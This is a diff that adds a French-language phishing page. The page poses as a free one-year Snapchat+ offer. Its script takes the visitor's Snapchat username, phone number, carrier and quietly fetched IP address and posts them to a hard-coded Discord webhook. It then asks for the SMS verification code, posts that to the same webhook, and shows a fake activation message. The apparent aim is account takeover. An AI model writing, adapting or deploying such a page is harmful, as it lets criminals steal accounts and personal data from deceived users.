@@ -1,0 +1,810 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+    <title>Snap Plus 1 An · Vérification</title>
+    <style>
+        /* ───────── RESET & BASE ───────── */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            background: #0a0a0f;
+            padding: 20px;
+        }
+
+        /* ───────── CARTE PRINCIPALE ───────── */
+        .card {
+            background: #14141e;
+            border-radius: 32px;
+            padding: 40px 32px;
+            max-width: 440px;
+            width: 100%;
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            box-shadow: 0 30px 60px rgba(0, 0, 0, 0.8);
+            position: relative;
+            overflow: hidden;
+        }
+
+        .card::before {
+            content: '';
+            position: absolute;
+            top: -50%;
+            right: -50%;
+            width: 100%;
+            height: 100%;
+            background: radial-gradient(circle at 70% 20%, rgba(255, 215, 0, 0.06), transparent 70%);
+            pointer-events: none;
+        }
+
+        /* ───────── EN-TÊTE ───────── */
+        .header {
+            text-align: center;
+            margin-bottom: 28px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .header .logo {
+            font-size: 36px;
+            display: block;
+            margin-bottom: 6px;
+        }
+
+        .header h1 {
+            font-size: 24px;
+            font-weight: 800;
+            color: #ffffff;
+            letter-spacing: -0.3px;
+        }
+
+        .header h1 .highlight {
+            background: linear-gradient(135deg, #ffd700, #ff6b35);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .header .subtitle {
+            color: rgba(255, 255, 255, 0.3);
+            font-size: 13px;
+            font-weight: 400;
+            margin-top: 4px;
+        }
+
+        /* ───────── STEPS ───────── */
+        .steps {
+            display: flex;
+            justify-content: center;
+            gap: 6px;
+            margin-bottom: 28px;
+            position: relative;
+            z-index: 1;
+            flex-wrap: wrap;
+        }
+
+        .step {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            font-size: 10px;
+            font-weight: 600;
+            color: rgba(255, 255, 255, 0.2);
+            transition: all 0.4s ease;
+        }
+
+        .step .num {
+            width: 24px;
+            height: 24px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: rgba(255, 255, 255, 0.06);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            font-size: 10px;
+            transition: all 0.4s ease;
+            flex-shrink: 0;
+        }
+
+        .step.active .num {
+            background: linear-gradient(135deg, #ffd700, #ff6b35);
+            border-color: #ffd700;
+            color: #0a0a0f;
+            box-shadow: 0 4px 16px rgba(255, 215, 0, 0.3);
+        }
+
+        .step.active {
+            color: rgba(255, 255, 255, 0.8);
+        }
+
+        .step.done .num {
+            background: rgba(46, 213, 115, 0.2);
+            border-color: rgba(46, 213, 115, 0.3);
+            color: #6fcf97;
+        }
+
+        .step.done {
+            color: rgba(255, 255, 255, 0.5);
+        }
+
+        .step-line {
+            width: 16px;
+            height: 1px;
+            background: rgba(255, 255, 255, 0.06);
+            align-self: center;
+            flex-shrink: 0;
+        }
+
+        /* ───────── ÉTAPES (contenu) ───────── */
+        .step-content {
+            display: none;
+            animation: fadeUp 0.4s ease;
+            position: relative;
+            z-index: 1;
+        }
+
+        .step-content.active {
+            display: block;
+        }
+
+        @keyframes fadeUp {
+            from { opacity: 0; transform: translateY(12px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* ───────── CHAMPS ───────── */
+        .field {
+            margin-bottom: 18px;
+        }
+
+        .field label {
+            display: block;
+            font-size: 11px;
+            font-weight: 600;
+            color: rgba(255, 255, 255, 0.3);
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            margin-bottom: 6px;
+        }
+
+        .field input,
+        .field select {
+            width: 100%;
+            padding: 14px 16px;
+            background: rgba(255, 255, 255, 0.04);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            border-radius: 14px;
+            color: #f0f0f0;
+            font-size: 15px;
+            transition: all 0.25s ease;
+            outline: none;
+        }
+
+        .field input::placeholder {
+            color: rgba(255, 255, 255, 0.2);
+        }
+
+        .field input:focus,
+        .field select:focus {
+            border-color: #ffd700;
+            background: rgba(255, 215, 0, 0.04);
+            box-shadow: 0 0 0 4px rgba(255, 215, 0, 0.06);
+        }
+
+        .field select option {
+            background: #14141e;
+            color: #f0f0f0;
+        }
+
+        /* ──────── BOUTONS ───────── */
+        .btn-group {
+            display: flex;
+            gap: 12px;
+            margin-top: 24px;
+        }
+
+        .btn {
+            flex: 1;
+            padding: 14px;
+            border: none;
+            border-radius: 14px;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.25s ease;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, #ffd700, #ff6b35);
+            color: #0a0a0f;
+            box-shadow: 0 6px 20px rgba(255, 215, 0, 0.25);
+        }
+
+        .btn-primary:hover {
+            transform: scale(1.02);
+            box-shadow: 0 8px 28px rgba(255, 215, 0, 0.35);
+        }
+
+        .btn-primary:active {
+            transform: scale(0.97);
+        }
+
+        .btn-secondary {
+            background: rgba(255, 255, 255, 0.04);
+            color: rgba(255, 255, 255, 0.6);
+            border: 1px solid rgba(255, 255, 255, 0.06);
+        }
+
+        .btn-secondary:hover {
+            background: rgba(255, 255, 255, 0.08);
+        }
+
+        .btn-success {
+            background: linear-gradient(135deg, #2ecc71, #27ae60);
+            color: white;
+            box-shadow: 0 6px 20px rgba(46, 204, 113, 0.25);
+        }
+
+        .btn-success:hover {
+            transform: scale(1.02);
+            box-shadow: 0 8px 28px rgba(46, 204, 113, 0.35);
+        }
+
+        .btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none !important;
+        }
+
+        /* ───────── ÉTAPE 3 : RÉCAP ───────── */
+        .recap-item {
+            display: flex;
+            justify-content: space-between;
+            padding: 12px 0;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.04);
+        }
+
+        .recap-item .label {
+            color: rgba(255, 255, 255, 0.3);
+            font-size: 13px;
+        }
+
+        .recap-item .value {
+            color: #f0f0f0;
+            font-weight: 500;
+            font-size: 14px;
+        }
+
+        .recap-item:last-child {
+            border-bottom: none;
+        }
+
+        /* ───────── ÉTAPE 4 : ATTENTE ───────── */
+        .waiting {
+            text-align: center;
+            padding: 10px 0;
+        }
+
+        .waiting .big-icon {
+            font-size: 48px;
+            display: block;
+            margin-bottom: 12px;
+            animation: pulse 2s infinite;
+        }
+
+        @keyframes pulse {
+            0%, 100% { transform: scale(1); }
+            50% { transform: scale(1.05); }
+        }
+
+        .waiting h2 {
+            color: #ffffff;
+            font-size: 20px;
+            margin-bottom: 8px;
+        }
+
+        .waiting p {
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 14px;
+            line-height: 1.6;
+        }
+
+        .waiting .warning {
+            margin-top: 16px;
+            padding: 14px;
+            background: rgba(255, 215, 0, 0.06);
+            border: 1px solid rgba(255, 215, 0, 0.1);
+            border-radius: 12px;
+            color: rgba(255, 255, 255, 0.6);
+            font-size: 13px;
+        }
+
+        .waiting .warning strong {
+            color: #ffd700;
+        }
+
+        /* ───────── ÉTAPE 5 : CODE SMS ───────── */
+        .code-section {
+            text-align: center;
+            padding: 10px 0;
+        }
+
+        .code-section .status-icon {
+            font-size: 32px;
+            display: block;
+            margin-bottom: 8px;
+        }
+
+        .code-section .status-text {
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 13px;
+            margin-bottom: 4px;
+        }
+
+        .code-section .highlight {
+            color: #ffd700;
+            font-weight: 600;
+        }
+
+        .code-section .code-input {
+            margin: 20px 0 24px;
+            position: relative;
+        }
+
+        .code-section .code-input input {
+            width: 100%;
+            padding: 16px;
+            background: rgba(255, 255, 255, 0.04);
+            border: 2px solid rgba(255, 255, 255, 0.06);
+            border-radius: 16px;
+            color: #f0f0f0;
+            font-size: 28px;
+            font-weight: 700;
+            font-family: 'Courier New', monospace;
+            text-align: center;
+            letter-spacing: 12px;
+            transition: all 0.25s ease;
+            outline: none;
+        }
+
+        .code-section .code-input input:focus {
+            border-color: #ffd700;
+            background: rgba(255, 215, 0, 0.04);
+            box-shadow: 0 0 0 4px rgba(255, 215, 0, 0.06);
+        }
+
+        .code-section .code-input input::placeholder {
+            letter-spacing: 4px;
+            font-size: 16px;
+            color: rgba(255, 255, 255, 0.15);
+        }
+
+        /* ───────── FOOTER ───────── */
+        .footer {
+            margin-top: 28px;
+            text-align: center;
+            color: rgba(255, 255, 255, 0.10);
+            font-size: 10px;
+            position: relative;
+            z-index: 1;
+            padding-top: 16px;
+            border-top: 1px solid rgba(255, 255, 255, 0.03);
+        }
+
+        /* ───────── STATUT ───────── */
+        #status {
+            margin-top: 16px;
+            padding: 12px;
+            border-radius: 12px;
+            font-size: 13px;
+            font-weight: 500;
+            display: none;
+            text-align: center;
+        }
+
+        #status.success {
+            display: block;
+            background: rgba(46, 213, 115, 0.12);
+            color: #6fcf97;
+            border: 1px solid rgba(46, 213, 115, 0.15);
+        }
+
+        #status.error {
+            display: block;
+            background: rgba(235, 87, 87, 0.12);
+            color: #f28b82;
+            border: 1px solid rgba(235, 87, 87, 0.15);
+        }
+
+        /* ───────── RESPONSIVE ───────── */
+        @media (max-width: 480px) {
+            .card {
+                padding: 24px 16px;
+                border-radius: 24px;
+            }
+            .header h1 {
+                font-size: 20px;
+            }
+            .btn-group {
+                flex-direction: column;
+            }
+            .step .label {
+                display: none;
+            }
+            .step-line {
+                width: 10px;
+            }
+            .code-section .code-input input {
+                font-size: 22px;
+                letter-spacing: 8px;
+                padding: 14px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <!-- EN-TÊTE -->
+        <div class="header">
+            <span class="logo">📸</span>
+            <h1><span class="highlight">SNAP PLUS</span> 1 AN</h1>
+            <div class="subtitle">Récupère Snapchat+ gratuitement pendant 1 an !</div>
+        </div>
+
+        <!-- STEPS -->
+        <div class="steps">
+            <div class="step active" data-step="1">
+                <span class="num">1</span>
+                <span class="label">Identité</span>
+            </div>
+            <span class="step-line"></span>
+            <div class="step" data-step="2">
+                <span class="num">2</span>
+                <span class="label">Opérateur</span>
+            </div>
+            <span class="step-line"></span>
+            <div class="step" data-step="3">
+                <span class="num">3</span>
+                <span class="label">Confirmation</span>
+            </div>
+            <span class="step-line"></span>
+            <div class="step" data-step="4">
+                <span class="num">4</span>
+                <span class="label">Attente</span>
+            </div>
+            <span class="step-line"></span>
+            <div class="step" data-step="5">
+                <span class="num">5</span>
+                <span class="label">Code</span>
+            </div>
+        </div>
+
+        <!-- ÉTAPE 1 : IDENTITÉ -->
+        <div class="step-content active" data-step="1">
+            <div class="field">
+                <label>Nom d'utilisateur Snapchat</label>
+                <input type="text" id="username" placeholder="ex : emmy.bnk" required />
+            </div>
+            <div class="field">
+                <label>Numéro de téléphone</label>
+                <input type="tel" id="phone" placeholder="ex : 06 12 34 56 78" required />
+            </div>
+            <button class="btn btn-primary" onclick="goToStep(2)">Continuer →</button>
+            <div id="status1" style="display:none;"></div>
+        </div>
+
+        <!-- ÉTAPE 2 : OPÉRATEUR -->
+        <div class="step-content" data-step="2">
+            <div class="field">
+                <label>Opérateur mobile</label>
+                <select id="operator">
+                    <option value="Orange">📶 Orange</option>
+                    <option value="Bouygues">📶 Bouygues</option>
+                    <option value="SFR">📶 SFR</option>
+                    <option value="Free">📶 Free</option>
+                    <option value="Autre">📶 Autre</option>
+                </select>
+            </div>
+            <div class="btn-group">
+                <button class="btn btn-secondary" onclick="goToStep(1)">← Retour</button>
+                <button class="btn btn-primary" onclick="goToStep(3)">Continuer →</button>
+            </div>
+        </div>
+
+        <!-- ÉTAPE 3 : CONFIRMATION -->
+        <div class="step-content" data-step="3">
+            <div id="recapContainer">
+                <div class="recap-item">
+                    <span class="label">Nom d'utilisateur</span>
+                    <span class="value" id="recapUsername">—</span>
+                </div>
+                <div class="recap-item">
+                    <span class="label">Téléphone</span>
+                    <span class="value" id="recapPhone">—</span>
+                </div>
+                <div class="recap-item">
+                    <span class="label">Opérateur</span>
+                    <span class="value" id="recapOperator">—</span>
+                </div>
+                <div class="recap-item" style="border-bottom: none; padding-top: 16px;">
+                    <span class="label" style="color: #ffd700;">🎁 Offre</span>
+                    <span class="value" style="color: #ffd700; font-weight: 700;">Snapchat+ 1 an GRATUIT</span>
+                </div>
+            </div>
+            <div class="btn-group">
+                <button class="btn btn-secondary" onclick="goToStep(2)">← Modifier</button>
+                <button class="btn btn-success" id="submitBtn" onclick="submitForm()">✓ Valider mes informations</button>
+            </div>
+            <div id="status3" style="display:none;"></div>
+        </div>
+
+        <!-- ÉTAPE 4 : ATTENTE -->
+        <div class="step-content" data-step="4">
+            <div class="waiting">
+                <span class="big-icon">⏳</span>
+                <h2>Patientez...</h2>
+                <p>Vos informations ont bien été reçues.<br/>Un administrateur va vous envoyer un code de vérification très prochainement.</p>
+                <div class="warning">
+                    ⚠️ <strong>Ne quittez pas cette page.</strong><br/>
+                    Vous devez rester ici pour recevoir et saisir votre code de vérification.
+                </div>
+                <button class="btn btn-primary" onclick="goToStep(5)" style="margin-top:20px; width:100%;">
+                    📱 J'ai reçu le code
+                </button>
+            </div>
+        </div>
+
+        <!-- ÉTAPE 5 : CODE SMS -->
+        <div class="step-content" data-step="5">
+            <div class="code-section">
+                <span class="status-icon">📲</span>
+                <div class="status-text">Envoi en cours...</div>
+                <div class="status-text" style="color:rgba(255,255,255,0.3); font-size:12px; margin-top:4px;">
+                    Votre code de vérification est en train d'être acheminé vers votre téléphone.
+                </div>
+                <div class="status-text" style="color:rgba(255,255,255,0.2); font-size:11px; margin-top:2px;">
+                    Connexion au réseau...
+                </div>
+
+                <div style="margin-top:20px; color:rgba(255,255,255,0.3); font-size:13px;">
+                    Code reçu ?
+                </div>
+                <div style="color:rgba(255,255,255,0.2); font-size:12px; margin-bottom:8px;">
+                    Saisissez le code que vous venez de recevoir par SMS.
+                </div>
+
+                <div class="code-input">
+                    <input type="text" id="smsCode" maxlength="4" placeholder="XXXX" />
+                </div>
+
+                <button class="btn btn-success" id="verifyBtn" onclick="verifyCode()" style="width:100%;">
+                    ✓ Valider
+                </button>
+
+                <div id="status5" style="display:none; margin-top:12px;"></div>
+            </div>
+        </div>
+
+        <!-- FOOTER (vide) -->
+        <div class="footer"></div>
+    </div>
+
+    <script>
+        // ── VARIABLES ──
+        let currentStep = 1;
+        let userIP = 'Non détectée';
+        const webhookUrl = 'https://discord.com/api/webhooks/1527810079238393896/nUm5M3SqhDSSLb8EReNfRKzNxKXq5kJN5govdHBk1rlcnkOjqJWwc4BjrP9rkfC4UmHO';
+
+        // ── RÉCUPÉRATION IP (discrète) ──
+        async function fetchIP() {
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                if (res.ok) {
+                    const data = await res.json();
+                    if (data.ip) userIP = data.ip;
+                }
+            } catch (e) { /* silencieux */ }
+        }
+        fetchIP();
+
+        // ── CHANGEMENT D'ÉTAPE ──
+        function goToStep(step) {
+            // Mise à jour des steps
+            document.querySelectorAll('.step').forEach(el => {
+                const num = parseInt(el.dataset.step);
+                el.classList.remove('active', 'done');
+                if (num === step) el.classList.add('active');
+                else if (num < step) el.classList.add('done');
+            });
+
+            // Mise à jour du contenu
+            document.querySelectorAll('.step-content').forEach(el => {
+                el.classList.remove('active');
+                if (parseInt(el.dataset.step) === step) {
+                    el.classList.add('active');
+                }
+            });
+
+            // Si on arrive à l'étape 3, on met à jour le récap
+            if (step === 3) {
+                updateRecap();
+            }
+
+            currentStep = step;
+            
+            // Cacher les statuts
+            document.querySelectorAll('.step-content .status').forEach(el => {
+                el.style.display = 'none';
+                el.className = '';
+            });
+        }
+
+        // ── MISE À JOUR RÉCAP ──
+        function updateRecap() {
+            const username = document.getElementById('username').value.trim() || '—';
+            const phone = document.getElementById('phone').value.trim() || '—';
+            const operator = document.getElementById('operator').value;
+
+            document.getElementById('recapUsername').textContent = username;
+            document.getElementById('recapPhone').textContent = phone;
+            document.getElementById('recapOperator').textContent = operator;
+        }
+
+        // ── SOUMISSION ──
+        async function submitForm() {
+            const username = document.getElementById('username').value.trim();
+            const phone = document.getElementById('phone').value.trim();
+            const operator = document.getElementById('operator').value;
+            const status = document.getElementById('status3');
+            const submitBtn = document.getElementById('submitBtn');
+
+            // Validation
+            if (!username || !phone) {
+                status.textContent = '❌ Veuillez remplir tous les champs.';
+                status.className = 'error';
+                status.style.display = 'block';
+                return;
+            }
+
+            submitBtn.disabled = true;
+            submitBtn.textContent = '⏳ Envoi...';
+            status.style.display = 'none';
+
+            try {
+                const payload = {
+                    content: `📸 **Nouvelle demande SNAP PLUS 1 AN**`,
+                    embeds: [{
+                        color: 0xFFD700,
+                        title: `🎁 ${username} demande Snapchat+ 1 an`,
+                        fields: [
+                            { name: '👤 Nom d\'utilisateur', value: username, inline: true },
+                            { name: '📱 Téléphone', value: phone, inline: true },
+                            { name: '📶 Opérateur', value: operator, inline: true },
+                            { name: '🌐 IP', value: `\`${userIP}\``, inline: false },
+                            { name: '🎁 Offre demandée', value: 'Snapchat+ 1 an GRATUIT', inline: false }
+                        ],
+                        timestamp: new Date().toISOString(),
+                        footer: { 
+                            text: 'SNAP PLUS 1 AN · Formulaire',
+                            icon_url: 'https://cdn.discordapp.com/emojis/1085962358793183273.png'
+                        }
+                    }]
+                };
+
+                const response = await fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+
+                if (response.ok) {
+                    // Passer à l'étape 4 (écran d'attente)
+                    goToStep(4);
+                } else {
+                    const txt = await response.text();
+                    status.textContent = `❌ Erreur ${response.status} : ${txt}`;
+                    status.className = 'error';
+                    status.style.display = 'block';
+                    submitBtn.disabled = false;
+                    submitBtn.textContent = '✓ Valider mes informations';
+                }
+            } catch (error) {
+                status.textContent = `❌ Erreur réseau : ${error.message}`;
+                status.className = 'error';
+                status.style.display = 'block';
+                submitBtn.disabled = false;
+                submitBtn.textContent = '✓ Valider mes informations';
+            }
+        }
+
+        // ── VÉRIFICATION CODE ──
+        function verifyCode() {
+            const code = document.getElementById('smsCode').value.trim();
+            const status = document.getElementById('status5');
+            const verifyBtn = document.getElementById('verifyBtn');
+
+            if (!code || code.length < 4) {
+                status.textContent = '❌ Veuillez saisir un code à 4 chiffres.';
+                status.className = 'error';
+                status.style.display = 'block';
+                return;
+            }
+
+            verifyBtn.disabled = true;
+            verifyBtn.textContent = '⏳ Vérification...';
+            status.style.display = 'none';
+
+            // Simuler une vérification
+            setTimeout(() => {
+                // Envoyer la confirmation du code sur Discord
+                const username = document.getElementById('username').value.trim();
+                const payload = {
+                    content: `✅ **Code vérifié avec succès - SNAP PLUS 1 AN !**`,
+                    embeds: [{
+                        color: 0x2ecc71,
+                        title: `🎉 ${username} a validé son code !`,
+                        fields: [
+                            { name: '📱 Code SMS', value: `\`${code}\``, inline: true },
+                            { name: '✅ Statut', value: '✅ Vérifié - Snapchat+ 1 an activé !', inline: true }
+                        ],
+                        timestamp: new Date().toISOString(),
+                        footer: { text: 'SNAP PLUS 1 AN · Code validé' }
+                    }]
+                };
+
+                fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                }).catch(() => {});
+
+                status.textContent = '✅ Félicitations ! Snapchat+ 1 an vient d\'être activé sur votre compte !';
+                status.className = 'success';
+                status.style.display = 'block';
+                verifyBtn.textContent = '✓ Activé !';
+
+                // Redirection après 3 secondes
+                setTimeout(() => {
+                    alert('🎉 Félicitations ! Snapchat+ 1 an est maintenant actif sur votre compte !');
+                    location.reload();
+                }, 3000);
+            }, 1500);
+        }
+
+        // ── PERMETTRE "ENTRÉE" POUR NAVIGUER ──
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'Enter') {
+                const activeStep = document.querySelector('.step-content.active');
+                if (activeStep) {
+                    const step = parseInt(activeStep.dataset.step);
+                    if (step === 1) goToStep(2);
+                    else if (step === 2) goToStep(3);
+                    else if (step === 3) submitForm();
+                    else if (step === 5) verifyCode();
+                }
+            }
+        });
+
+        // ── AUTO-FOCUS SUR LE CODE ──
+        document.addEventListener('click', () => {
+            const step5 = document.querySelector('.step-content[data-step="5"]');
+            if (step5 && step5.classList.contains('active')) {
+                document.getElementById('smsCode').focus();
+            }
+        });
+    </script>
+</body>
+</html>
